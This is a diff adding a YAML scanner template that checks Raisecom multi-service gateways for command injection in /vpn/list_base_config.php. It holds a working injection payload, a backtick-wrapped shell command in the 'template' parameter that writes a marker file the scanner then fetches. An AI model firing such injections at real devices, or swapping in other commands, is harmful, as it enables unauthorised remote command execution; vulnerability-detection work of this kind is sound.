@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0621
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /vpn/list_base_config.php?type=mod&parts=base_config&template=%60echo+TSSRAIS12345+%3E+/www/tmp/info.php%60
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第 1 步：写入仅含标记串的文件（无任何可执行代码）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /tmp/info.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第 2 步：取回标记文件，验证写入与解析是否成立
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSRAIS12345
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞斯康达多业务网关 list_base_config.php 命令注入
+    Description: |-
+      瑞斯康达的 /vpn/list_base_config.php 接口存在命令注入（标记验证）漏洞。
+      两步标记验证：① 利用注入写入仅含标记串的文件（无任何可执行代码）；② 取回该文件，命中标记串即判定。命中后请人工删除标记文件。
+      落盘路径与版本/部署相关，第二步 404 时判不命中（宁漏报不误报）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置（注入类轮换数据库凭据、文件读取类排查敏感文件是否泄露、命令执行类排查失陷迹象）。
+    AffectedProducts: 瑞斯康达
+  en:
+    Name: Raisecom Gateway Command Injection (Marker Verification)
+    Description: |-
+      The /vpn/list_base_config.php endpoint of Raisecom Gateway is affected.
+      Two-step marker verification: (1) write a file containing only the marker via injection (no executable code); (2) fetch it — the marker confirms it. Delete the marker file after a hit.
+      Save paths vary; a 404 on step 2 means no match (prefer misses over false positives).
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation to the endpoint; remediate by vulnerability type after a hit.
+    AffectedProducts: Raisecom Gateway
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
